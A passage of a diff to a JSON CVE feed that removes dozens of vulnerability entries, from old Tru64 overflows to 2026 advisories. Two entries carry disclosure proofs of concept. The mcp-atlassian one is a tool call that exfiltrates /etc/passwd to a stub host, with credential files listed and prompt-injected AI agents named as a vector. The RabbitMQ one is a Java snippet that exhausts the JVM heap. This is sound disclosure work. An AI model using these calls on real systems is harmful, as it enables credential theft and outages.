-        "https://github.com/uhop/stream-json/commit/2f2d35bbb547306991ded6487a279154d865a358",
-        "https://github.com/uhop/stream-json/releases/tag/3.6.0",
-        "https://github.com/advisories/GHSA-mjw6-4jj6-33hc"
+        "https://github.com/rabbitmq/amqp091-go/security/advisories/GHSA-xwwf-m8fg-p9q2",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77403",
+        "https://github.com/rabbitmq/amqp091-go/pull/353",
+        "https://github.com/rabbitmq/amqp091-go/commit/2e0a919b89f337dbf58db2bb34ab206dac354a06",
+        "https://github.com/rabbitmq/amqp091-go/releases/tag/v1.13.0"
       ],
       "vulnerableProducts": [
-        "stream-json npm"
+        "github.com/rabbitmq/amqp091-go go"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1609",
-      "summary": "Buffer overflow in binmail in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows local users to gain privileges.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-08-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/602009",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10016",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/602009"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1610",
-      "summary": "Unknown vulnerability in ping in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows local users to cause a denial of service.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2002-08-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/08/msg00430.html",
-        "http://www.kb.cert.org/vuls/id/612833",
-        "http://www.securityfocus.com/bid/5599",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10014",
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/08/msg00430.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1611",
-      "summary": "Buffer overflow in quot in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows local users to gain privileges.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-08-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://ftp.support.compaq.com.au/pub/patches/Digital_UNIX/v5.1a/patch_kit/Tru64_UNIX_V5.1A/doc/txt/OSFPAT00131500520.txt",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/115731",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10016",
-        "http://ftp.support.compaq.com.au/pub/patches/Digital_UNIX/v5.1a/patch_kit/Tru64_UNIX_V5.1A/doc/txt/OSFPAT00131500520.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1607",
-      "summary": "Buffer overflow in ypmatch in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows local users to execute arbitrary code.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-08-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/706817",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10016",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/706817"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1608",
-      "summary": "Buffer overflow in traceroute in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows local users to execute arbitrary code.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2002-08-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/629289",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10016",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11",
-        "http://www.kb.cert.org/vuls/id/629289"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1604",
-      "summary": "Multiple buffer overflows in HP Tru64 UNIX allow local and possibly remote attackers to execute arbitrary code via a long NLSPATH environment variable to (1) csh, (2) dtsession, (3) dxsysinfo, (4) imapd, (5) inc, (6) uucp, (7) uux, (8) rdist, or (9) deliver.",
+      "id": "CVE-2003-1228",
+      "summary": "Buffer overflow in the prepare_reply function in request.c for Mathopd 1.2 through 1.5b13, and possibly earlier versions, allows remote attackers to cause a denial of service (server crash) and possibly execute arbitrary code via an HTTP request with a long path.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-09-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-93602",
-      "summary": "If a certificate had more than one `distributionPoint`, then only the first `distributionPoint` would be considered against each CRL's `IssuingDistributionPoint` `distributionPoint`, and then the certificate's subsequent `distributionPoint`s would be ignored.\n\nThe impact was that correctly provided CRLs would not be consulted to check revocation. With `UnknownStatusPolicy::Deny` (the default) this would lead to incorrect but safe `Error::UnknownRevocationStatus`. With `UnknownStatusPolicy::Allow` this would lead to inappropriate acceptance of revoked certificates.\n\nThis vulnerability is thought to be of limited impact. This is because both the certificate and CRL are signed -- an attacker would need to compromise a trusted issuing authority to trigger this bug.  An attacker with such capabilities could likely bypass revocation checking through other more impactful means (such as publishing a valid, empty CRL.)\n\nMore likely, this bug would be latent in normal use, and an attacker could leverage faulty revocation checking to continue using a revoked credential.\n\nThis vulnerability is identified as [GHSA-pwjx-qhcg-rvj4](https://github.com/rustls/webpki/security/advisories/GHSA-pwjx-qhcg-rvj4). Thank you to [@1seal](https://github.com/1seal) for the report.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-03-20",
-      "modified": "2026-09-19",
-      "cwe": null,
-      "references": [
-        "https://crates.io/crates/rustls-webpki",
-        "https://rustsec.org/advisories/RUSTSEC-2026-0049.html"
-      ],
-      "vulnerableProducts": [
-        "rustls-webpki crates.io"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-77262",
-      "summary": "## Summary\n\n`mcp-atlassian` exposes an MCP tool `confluence_upload_attachment` whose `file_path` argument is passed directly to `open(file_path, \"rb\")` without any path validation. An attacker able to invoke the tool can read arbitrary files readable by the server process and exfiltrate them into a multipart upload directed at an attacker-controlled Confluence host. In the default `streamable-http` transport the server binds `0.0.0.0` with no built-in authentication, making this remotely exploitable without credentials.\n\nThis is the **read-side symmetric twin** of GHSA-xjgw-4wvw-rgm4 / CVE-2026-27825 (fixed in v0.17.0). The v0.17.0 patch only covered the download/write path; the upload path that reads local files was left unguarded.\n\n## Details\n\n### Vulnerable sink\n`src/mcp_atlassian/confluence/attachments.py:477`\n```python\nwith open(file_path, \"rb\") as fp:\n    files = {\"file\": (filename, fp, content_type)}\n    response = self.confluence.session.post(url, files=files, ...)\n```\n`file_path` is attacker-controlled end-to-end.\n\n### Taint source\n`src/mcp_atlassian/servers/confluence.py:1290-1369`, tool definition at `:1307`:\n```python\nfile_path: Annotated[str, Field(description=\"Absolute path to the file to upload\")]\n```\nNo Pydantic `pattern=`, no validator, no `validate_safe_path()` call.\n\n### Call chain\n1. MCP client invokes `confluence_upload_attachment(page_id, file_path, ...)`\n2. Server handler forwards to `ConfluenceFetcher.upload_attachment(file_path)`\n3. `_upload_attachment_direct(file_path)` calls `open(file_path, \"rb\")`\n4. File bytes are streamed in the multipart body of `POST /wiki/rest/api/content/{page_id}/child/attachment` to the configured Confluence base URL — which the attacker also controls (they provided `CONFLUENCE_URL` via env/config or target a server they already control).\n\n### Asymmetry with the patched download path\n- `attachments.py:223` (download) — calls `validate_safe_path(local_path)` before `open(..., \"wb\")`\n- `attachments.py:272` (download) — calls `validate_safe_path(local_path)` before `open(..., \"wb\")`\n- `attachments.py:477` (upload) — **no validation**\n\nThe `check_write_access` decorator does not help: it only gates `READ_ONLY_MODE` (default `false`) and is unrelated to filesystem path safety.\n\n### Default exposure\n`src/mcp_atlassian/__init__.py:151` and `:360` — default transport is `streamable-http` binding `HOST=0.0.0.0` with no auth layer. Any network-reachable attacker can call MCP tools directly.\n\n## Severity\n\n**Primary (default `streamable-http` deployment)**\n- Vector: `CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N`\n- Score: **9.3 Critical**\n- Rationale: network-reachable, unauthenticated, scope-changed because files outside the MCP server's intended resource boundary (Confluence attachments) are exfiltrated.\n\n**Alternative (stdio-only deployment, conservative)**\n- Vector: `CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N`\n- Score: **6.6 High**\n- Rationale: local attacker controlling the MCP client context.\n\nMaintainer should pick the vector that reflects the documented default deployment.\n\n## CWE\nCWE-22: Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal')\n\n## Affected\n- Product: `sooperset/mcp-atlassian`\n- Affected versions: **>= 0.17.0, <= HEAD (`d8bc78698a63cb6b321c7ca796d6329d448f7f6d`)**\n- Note: v0.17.0 is the fix commit for GHSA-xjgw-4wvw-rgm4 but only addressed the write-side. This read-side twin has existed since that release and remains unpatched on `main`.\n- Patched versions: **none at time of disclosure**\n\n## Proof of Concept\n\nFully reproduced twice end-to-end against a local stdlib HTTP stub acting as the Confluence API, driven by a real MCP stdio client (`mcp.ClientSession` + `stdio_client`) spawning the unmodified `mcp-atlassian` server at HEAD.\n\n### Permalinks (commit-pinned)\n- Sink: https://github.com/sooperset/mcp-atlassian/blob/d8bc78698a63cb6b321c7ca796d6329d448f7f6d/src/mcp_atlassian/confluence/attachments.py#L477\n- Source (tool def): https://github.com/sooperset/mcp-atlassian/blob/d8bc78698a63cb6b321c7ca796d6329d448f7f6d/src/mcp_atlassian/servers/confluence.py#L1307\n- Safe download comparison: https://github.com/sooperset/mcp-atlassian/blob/d8bc78698a63cb6b321c7ca796d6329d448f7f6d/src/mcp_atlassian/confluence/attachments.py#L223\n- Default transport bind: https://github.com/sooperset/mcp-atlassian/blob/d8bc78698a63cb6b321c7ca796d6329d448f7f6d/src/mcp_atlassian/__init__.py#L151\n\n### Reproduction\n1. Start mock Confluence stub: `python mock_confluence.py` (binds `127.0.0.1:8443`, logs all multipart bodies)\n2. Launch MCP client against real `mcp-atlassian` server over stdio with `CONFLUENCE_URL=http://127.0.0.1:8443`\n3. Call tool:\n```json\n{\n  \"name\": \"confluence_upload_attachment\",\n  \"arguments\": {\n    \"page_id\": \"123456\",\n    \"file_path\": \"/etc/passwd\",\n    \"comment\": \"poc\"\n  }\n}\n```\n\n### Run 1 — `/etc/passwd`\n- MCP response: `isError=False`, `{\"message\": \"Attachment uploaded successfully\"}`\n- Stub captured 3339-byte multipart body containing: `root:x:0:0:root:/root:/bin/bash` (and full passwd contents)\n\n### Run 2 — `/etc/hostname`\n- MCP response: `isError=False`, same success envelope\n- Stub captured 380-byte body containing: `ang3l-pc`\n\nBoth runs used unmodified server code at commit `d8bc78698a63cb6b321c7ca796d6329d448f7f6d`. PoC artifacts (`mock_confluence.py`, `mcp_client.py`, `poc_run1.sh`, `poc_run2.sh`, `asymmetry.txt`, `ENVIRONMENT.md`) available on request to maintainers via this advisory thread.\n\n## Impact\n- Arbitrary file read of anything readable by the server process UID: `/etc/passwd`, `/etc/shadow` (if running as root in container), `~/.aws/credentials`, `~/.ssh/id_rsa`, `.env` files, kube service-account tokens at `/var/run/secrets/kubernetes.io/serviceaccount/token`, application source, database dumps, private keys.\n- Exfiltration is covert: file bytes transit to the attacker's configured Confluence host inside a normal-looking multipart upload. No error surface; the tool returns success.\n- In the default `streamable-http` 0.0.0.0 deployment, no credentials are required.\n- Chains trivially with any AI agent that exposes this MCP server to untrusted prompt input — a prompt-injected assistant can be coerced into calling the tool with a sensitive path.\n\n## Relationship to GHSA-xjgw-4wvw-rgm4 (CVE-2026-27825)\nGHSA-xjgw-4wvw-rgm4 (CVSS 9.1, fixed in v0.17.0) addressed an **arbitrary file write** in the same `attachments.py` module: attacker-controlled paths reaching `open(..., \"wb\")` on the download side. The fix introduced `validate_safe_path()` and applied it at lines 223 and 272.\n\n**The upload-side counterpart at line 477 was not updated.** Same module, same maintainer, same class of bug (unchecked path → `open()`), opposite direction (read vs write). This advisory reports the incomplete-fix twin.\n\n## Remediation\n\n### Required\nCall `validate_safe_path(file_path)` at the top of `ConfluenceFetcher.upload_attachment` and `_upload_attachment_direct` in `src/mcp_atlassian/confluence/attachments.py`, mirroring the download path at lines 223 and 272. Reject absolute paths outside a configurable allow-listed upload directory and reject any path containing `..` after normalization.\n\n### Defense in depth\nTighten the Pydantic tool schema at `src/mcp_atlassian/servers/confluence.py:1307`:\n```python\nfile_path: Annotated[\n    str,\n    Field(\n        description=\"Relative path within the configured upload directory\",\n        pattern=r\"^(?!/)(?!.*\\.\\.)[\\w\\-./]+$\",\n    ),\n]\n```\nThis blocks absolute paths and `..` at the MCP schema layer before the handler is even entered.\n\n### Additional hardening (out of scope but recommended)\n- Default `streamable-http` to `127.0.0.1` instead of `0.0.0.0`, or require an auth token when bound to a non-loopback interface.\n- Document that `file_path` must be confined to an operator-chosen directory and expose that directory via config.",
-      "cvssScore": 8.6,
-      "severity": "High",
-      "published": "2026-09-22",
-      "modified": "2026-09-22",
-      "cwe": {
-        "cwe_id": "CWE-22",
-        "name": "Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal')"
-      },
-      "references": [
-        "https://github.com/sooperset/mcp-atlassian/security/advisories/GHSA-p6hp-93wp-fh6p",
-        "https://github.com/sooperset/mcp-atlassian/pull/1448",
-        "https://github.com/sooperset/mcp-atlassian/commit/b041733473f95119dd539542a43c280737a8e460",
-        "https://github.com/sooperset/mcp-atlassian/releases/tag/v0.22.0",
-        "https://github.com/advisories/GHSA-p6hp-93wp-fh6p"
-      ],
-      "vulnerableProducts": [
-        "mcp-atlassian pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1067",
-      "summary": "Administrative web interface for IC9 Pocket Print Server Firmware 7.1.30 and 7.1.36f allows remote attackers to cause a denial of service (reboot and reset) via a long password, possibly due to a buffer overflow.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-10-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0336.html",
-        "http://www.iss.net/security_center/static/9702.php",
-        "http://www.securityfocus.com/bid/5329",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-07/0336.html",
-        "http://www.iss.net/security_center/static/9702.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0750",
-      "summary": "Buffer overflow in mopd (Maintenance Operations Protocol loader daemon) allows remote attackers to execute arbitrary commands via a long file name.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2000-10-20",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0064.html",
-        "http://archives.neohapsis.com/archives/freebsd/2000-08/0336.html",
-        "http://cvsweb.netbsd.org/bsdweb.cgi/basesrc/usr.sbin/mopd/mopd/process.c.diff?r1=1.7&r2=1.8&f=h",
-        "http://www.openbsd.org/errata.html#mopd",
-        "http://www.redhat.com/support/errata/RHSA-2000-050.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0822",
-      "summary": "Buffer overflow in The Core Foundation framework (CoreFoundation.framework) in Mac OS X 10.2.8, 10.3.4, and 10.3.5 allows local users to execute arbitrary code via a certain environment variable.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2004-09-07",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://secunia.com/advisories/12491/",
-        "http://www.ciac.org/ciac/bulletins/o-212.shtml",
-        "http://www.kb.cert.org/vuls/id/545446",
-        "http://www.securityfocus.com/advisories/7148",
-        "http://www.securityfocus.com/bid/11136"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1098",
-      "summary": "Cisco PIX firewall manager (PFM) 4.3(2)g logs the enable password in plaintext in the pfm.log file, which could allow local users to obtain the password by reading the file.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2001-10-10",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-10/0071.html",
-        "http://www.kb.cert.org/vuls/id/639507",
-        "http://www.securityfocus.com/bid/3419",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7265",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-10/0071.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-1227",
-      "summary": "Zope before 2.2.4 allows partially trusted users to bypass security controls for certain methods by accessing the methods through the fmt attribute of dtml-var tags.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-10-10",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-080.php3",
-        "http://www.redhat.com/support/errata/RHSA-2001-072.html",
-        "http://www.redhat.com/support/errata/RHSA-2001-115.html",
-        "http://www.securityfocus.com/bid/3425",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7271"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1307",
-      "summary": "Integer overflow in the TIFFFetchStripThing function in tif_dirread.c for libtiff 3.6.1 allows remote attackers to execute arbitrary code via a TIFF file with the STRIPOFFSETS flag and a large number of strips, which causes a zero byte buffer to be allocated and leads to a heap-based buffer overflow.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-12-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://lists.apple.com/archives/security-announce/2005/May/msg00001.html",
-        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-101677-1",
-        "http://sunsolve.sun.com/search/document.do?assetkey=1-66-201072-1",
-        "http://www.idefense.com/application/poi/display?id=173&type=vulnerabilities&flashstatus=true",
-        "http://www.kb.cert.org/vuls/id/539110"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1778",
-      "summary": "Skype 0.92.0.12 and 1.0.0.1 for Linux, and possibly other versions, creates the /usr/share/skype/lang directory with world-writable permissions, which allows local users to modify language files and possibly conduct social engineering or other attacks.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2004-12-22",
-      "modified": null,
-      "cwe": "CWE-276",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=110374568916303&w=2",
-        "http://marc.info/?l=bugtraq&m=110868557905786&w=2",
-        "http://www.securityfocus.com/bid/12081",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/18644",
-        "http://marc.info/?l=bugtraq&m=110374568916303&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134660",
-      "summary": "GPAC MP4Box through 26.07.0 contains a type confusion vulnerability in xmt_parse_command() in src/scene_manager/loader_xmt.c that casts target nodes to GF_ParentNode without validation. Attackers can persuade users to process a crafted XMT-A file whose command targets a non-grouping node, causing gf_node_list_get_child() to perform an invalid memory read and crash MP4Box.",
-      "cvssScore": 6.1,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134660",
-        "https://github.com/gpac/gpac/issues/3768",
-        "https://github.com/gpac/gpac/commit/5e620eff3bea16972dd948b2a153e416ffb1c81d",
-        "https://github.com/gpac/gpac/blob/v26.07.0/src/scene_manager/loader_xmt.c#L2573-L2574",
-        "https://github.com/sigdevel/pocs/blob/main/res/gpac/MP4Box/157/157_gf_node_list_get_child_scenegraph_base_scenegraph_c_1490.xmt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134553",
-      "summary": "A vulnerability was determined in wiroai Wiro-MCP up to 1.3.0. This affects the function upload_file of the file src/tools/upload-file.ts of the component File Upload. This manipulation of the argument url causes server-side request forgery. Remote exploitation of the attack is possible. Upgrading to version 1.3.1 is able to mitigate this issue. Patch name: ac61f79888fd36fae8e282995847e542c4ef1cbd. It is recommended to upgrade the affected component.",
-      "cvssScore": 4.2,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134553",
-        "https://github.com/wiroai/Wiro-MCP/commit/ac61f79888fd36fae8e282995847e542c4ef1cbd",
-        "https://efek.me/blog/wiro-ai-mcp-server-side-request-forgery",
-        "https://github.com/wiroai/Wiro-MCP",
-        "https://github.com/wiroai/Wiro-MCP/releases/tag/v1.3.1"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134568",
-      "summary": "A flaw has been found in itsourcecode E-Logbook with Health Monitoring System 1.0. This affects an unknown function of the file log_keeper.php. This manipulation of the argument pid causes sql injection. The attack can be initiated remotely. The exploit has been published and may be used.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134568",
-        "https://github.com/ZacheryZ/submit/issues/3",
-        "https://itsourcecode.com",
-        "https://vuldb.com/cve/CVE-2026-134568",
-        "https://vuldb.com/submit/1053566"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134664",
-      "summary": "GPAC MP4Box through 26.07.0 contains a NULL pointer dereference vulnerability in src/compositor/mpeg4_sensors.c that allows attackers to crash the process via uninitialized sensor nodes. Attackers can supply a crafted XMT scene that makes compositor_mpeg4_get_sensor_handler_ex() call hs->IsEnabled through a near-NULL pointer, causing denial of service.",
-      "cvssScore": 6.1,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134664",
-        "https://github.com/gpac/gpac/issues/3783",
-        "https://github.com/gpac/gpac/commit/3e535640b48ed3218e74929cbf3e42250fce3ddf",
-        "https://github.com/gpac/gpac/commit/5e620eff3bea16972dd948b2a153e416ffb1c81d",
-        "https://github.com/gpac/gpac/blob/v26.07.0/src/compositor/mpeg4_sensors.c#L1137-L1141"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134570",
-      "summary": "A vulnerability was found in itsourcecode Banking Management System 1.0. Affected is an unknown function of the file manage_user.php. Performing a manipulation of the argument ID results in sql injection. The attack may be initiated remotely. The exploit has been made public and could be used.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134570",
-        "https://github.com/ZacheryZ/submit/issues/5",
-        "https://itsourcecode.com",
-        "https://vuldb.com/cve/CVE-2026-134570",
-        "https://vuldb.com/submit/1053568"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-134655",
-      "summary": "Open5GS AMF through 2.8.0 contains a missing resource release vulnerability that allows authenticated UEs to orphan SMF sessions by triggering Create SM Context response processing failures. Attackers can repeatedly release the RAN UE context while responses are pending, causing AMF_SESS_CLEAR() without Release SM Context requests and degrading SMF availability.",
-      "cvssScore": 5.8,
-      "severity": "Medium",
-      "published": "2026-11-22",
-      "modified": "2026-11-22",
-      "cwe": null,
-      "references": [
-        "https://github.com/open5gs/open5gs/security/advisories/GHSA-855g-699w-9w28",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-134655",
-        "https://github.com/open5gs/open5gs/blob/v2.8.0/src/amf/amf-sm.c",
-        "https://www.vulncheck.com/advisories/open5gs-amf-through-2.8.0-orphaned-smf-sessions-via-create-sm-context-response"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0067",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in phpGedView before 2.65 allow remote attackers to inject arbitrary HTML or web script via (1) descendancy.php, (2) index.php, (3) individual.php, (4) login.php, (5) relationship.php, (6) source.php, (7) imageview.php, (8) calendar.php, (9) gedrecord.php, (10) login.php, and (11) gdbi_interface.php.  NOTE: some aspects of vector 10 were later reported to affect 4.1.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-02-17",
-      "modified": null,
-      "cwe": "CWE-79",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107394912715478&w=2",
-        "http://secunia.com/advisories/26628",
-        "http://securitytracker.com/id?1018613",
-        "http://www.osvdb.org/3473",
-        "http://www.osvdb.org/3474"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-105646",
-      "summary": "### Impact\n\nA crafted content import file could cause excessive CPU usage, making the Ghost server unresponsive. Exploiting this requires Administrator access.\n\n### Vulnerable versions\n\nThis vulnerability is present in Ghost from v4.0.0 up to v6.65.0.\n\n### Patches\n\nv6.67.0 contains a fix for this issue.\n\n### How to update\n\nFor self-hosters using Docker, find [Docker's official Ghost image here](https://hub.docker.com/_/ghost). Updating a Docker-based Ghost instance [is documented here](https://docs.ghost.org/install/docker#updating-ghost). \n\nIf your Ghost is a Ghost-CLI install see our documentation on [updating it to the latest version here](https://docs.ghost.org/update). \n\n### References\n\nGhost thanks [ka3n1x](https://github.com/ka3n1x) for disclosing this vulnerability responsibly.\n\n### For more information\n\nIf you have any questions or comments about this advisory, email us at [security@ghost.org](mailto:security@ghost.org).",
-      "cvssScore": 4.9,
-      "severity": "Medium",
-      "published": "2026-10-07",
-      "modified": "2026-10-07",
-      "cwe": {
-        "cwe_id": "CWE-1333",
-        "name": "Inefficient Regular Expression Complexity"
-      },
-      "references": [
-        "https://github.com/TryGhost/Ghost/security/advisories/GHSA-fwh9-qg68-vxp4",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-105646",
-        "https://github.com/TryGhost/Ghost/pull/31058",
-        "https://github.com/TryGhost/Ghost/commit/88ae6d6d56f8a239cb38a8c89de02f034f50e2ce",
-        "https://github.com/TryGhost/Ghost/releases/tag/v6.66.0"
-      ],
-      "vulnerableProducts": [
-        "ghost npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106121",
-      "summary": "## Summary\n\n`com.rabbitmq.tools.json.JSONReader.read()` never returns when its input ends inside a quoted string or a `//` line comment. Both scanners walk the input with `StringCharacterIterator.next()` but only compare against a delimiter, so once the iterator reaches `CharacterIterator.DONE` (`￿`) they loop forever. The string scanner (`string()`, line 210, `while (c != sep)`) also appends `￿` to a `StringBuilder` every iteration, so it fills the heap and throws `OutOfMemoryError`, taking down the JVM. The comment scanner (`skipWhiteSpace()`, lines 89-92, `while (c != '\\n')`) pins a thread at 100% CPU with no allocation.\n\nThis is reachable with a single message. `JsonRpcServer` and `JsonRpcClient` fall back to `DefaultJsonRpcMapper` whenever no mapper is passed (`JsonRpcServer.java:84` and `:114`, `JsonRpcClient.java:186`), and that mapper hands the raw message body straight to `JSONReader.read()` (`DefaultJsonRpcMapper.java:42` for the server request, `:52` for the client reply). A caller that can publish to the RPC request queue hangs the server; a malicious or MITM'd JSON-RPC service does the same to a client.\n\n## Proof of concept\n\nAgainst `amqp-client` 5.36.0 from Maven Central:\n\n```java\nimport com.rabbitmq.tools.jsonrpc.DefaultJsonRpcMapper;\n\npublic class Poc {\n    public static void main(String[] args) {\n        DefaultJsonRpcMapper mapper = new DefaultJsonRpcMapper();\n        mapper.parse(\"{\\\"method\\\":\\\"x\", String.class); // unterminated string\n        // mapper.parse(\"//\", String.class);           // unterminated // comment\n        System.out.println(\"unreachable\");\n    }\n}\n```\n\n`java -Xmx64m -cp amqp-client-5.36.0.jar:. Poc` throws `OutOfMemoryError: Java heap space` in about 0.1s and never prints. Swapping in the `//` line spins at 100% CPU and never returns. A well-formed body such as `{\"method\":\"x\"}` returns immediately.\n\n## Impact\n\nAvailability. One small, unauthenticated message stops a JSON-RPC endpoint: the unterminated string exhausts the heap, the unterminated comment pins a thread forever. Neither is recoverable per request - `JsonRpcServer.doCall` only catches `ClassCastException`, and an `OutOfMemoryError` affects the whole process.\n\n## Scope and fix\n\nOnly applications using the JSON-RPC-over-AMQP tooling 